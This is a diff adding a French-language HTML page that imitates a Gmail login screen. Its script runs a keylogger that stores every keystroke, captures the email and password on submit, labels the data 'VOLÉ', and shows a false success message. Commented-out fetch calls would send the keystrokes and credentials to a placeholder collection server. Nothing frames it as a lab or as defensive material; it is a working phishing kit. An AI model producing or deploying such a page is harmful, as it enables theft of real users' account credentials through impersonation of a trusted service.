@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <title>Connexion Gmail</title>
+  <style>
+    body{font-family:Arial;display:flex;justify-content:center;align-items:center;height:100vh;background:#f1f3f4;}
+    .box{background:#fff;padding:40px;border-radius:12px;box-shadow:0 0 20px #ccc;width:320px;}
+    input{width:100%;padding:10px;margin:8px 0;border:1px solid #ccc;border-radius:6px;box-sizing:border-box;}
+    button{width:100%;padding:10px;background:#1a73e8;color:#fff;border:none;border-radius:6px;cursor:pointer;font-size:16px;}
+    h2{text-align:center;}
+  </style>
+</head>
+<body>
+  <div class="box">
+    <h2>Gmail</h2>
+    <form id="f">
+      <input type="text"     id="user"  placeholder="E-mail" required>
+      <input type="password" id="pass"  placeholder="Mot de passe" required>
+      <button type="submit">Se connecter</button>
+    </form>
+  </div>
+
+<script>
+// 🔑 Keylogger : capture TOUT ce qui est tapé
+let frappe = "";
+document.addEventListener("keydown", e => {
+  frappe += e.key;
+  localStorage.setItem("log", frappe);   // stockage local
+  // 👉 ou envoi serveur :
+  // fetch("https://ton-serveur.com/log", {method:"POST", body: frappe});
+});
+
+// 📤 À la soumission, on attrape les champs
+document.getElementById("f").addEventListener("submit", e => {
+  e.preventDefault();
+  const data = {
+    email:    document.getElementById("user").value,
+    password: document.getElementById("pass").value,
+    frappes:  frappe,
+    date:     new Date().toLocaleString(),
+    ua:       navigator.userAgent
+  };
+  console.log("VOLÉ ➜", data);
+  // Envoi vers ton serveur (PHP, Node, Google Sheets…)
+  // fetch("https://ton-serveur.com/collect", {
+  //   method:"POST",
+  //   headers:{"Content-Type":"application/json"},
+  //   body: JSON.stringify(data)
+  // });
+  alert("Connexion réussie ✅"); // fausse confirmation
+  frappe = "";
+});
+</script>
+</body>
+</html>
